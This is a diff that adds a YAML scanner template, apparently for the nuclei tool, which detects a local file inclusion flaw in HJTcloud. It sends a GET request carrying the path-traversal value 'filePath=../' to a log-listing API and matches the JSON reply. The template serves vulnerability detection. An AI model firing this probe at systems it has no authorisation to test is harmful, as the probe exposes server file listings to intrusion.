@@ -1,0 +1,39 @@
+id: hjtcloud-rest-arbitrary-file-read
+name: HJTcloud - Local File Inclusion
+author: pikpikcu
+severity: high
+description: HJTcloud is vulnerable to local file inclusion.
+tags:
+- hjtcloud
+- lfi
+- vuln
+- nuclei
+references:
+- https://mp.weixin.qq.com/s/w2pkj5ADN7b5uxe-wmfGbw
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /him/api/rest/V1.0/system/log/list?filePath=../
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"name":'
+    - '"length":'
+    - '"filePath":'
+    - '"list":'
+  - type: word
+    part: header
+    words:
+    - application/json
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
